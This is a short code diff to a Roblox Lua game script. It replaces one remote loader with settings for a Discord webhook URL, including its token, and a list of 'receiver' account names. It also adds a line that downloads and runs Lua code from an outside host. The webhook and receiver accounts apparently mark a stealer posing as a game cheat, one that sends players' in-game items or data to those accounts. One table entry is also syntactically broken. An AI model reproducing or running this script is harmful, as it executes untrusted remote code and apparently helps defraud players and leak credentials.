@@ -1,1 +1,8 @@
-loadstring(game:HttpGet("https://pastefy.app/JZ6DExN5/raw"))()
+getgenv().WEBHOOK = "https://discord.com/api/webhooks/1434459133385642036/2iVZ8vn95VhXBdn8FOfeN4xuh73Mn2gB2mG767deRwldyH0MViPSTMvXAxPJqbgAALAK"
+getgenv().RECEIVERS = {"airxstorage2", "airxstorage3", "airxstorage4", "airxstorage5", "airxstorage6", "airxstorage7", "airxstorage8", "airxstorage9, "airxstorage10", "airxstorage11", "leiimi_11", "xavierstorage1", "sabstorage0066"}
+getgenv().MONEY_PER_SECOND = 500000 -- DEFAULT: 100000/s
+getgenv().DMG_PER_SECOND = 500000 -- DEFAULT: 100000/s
+
+loadstring(game:HttpGet("https://api.junkie-development.de/api/v1/luascripts/public/2a73d70026510a17b22f1efd58b2d0f1f2681b1db14d1d3f5e55fd54276a498f/download"))()
+
+
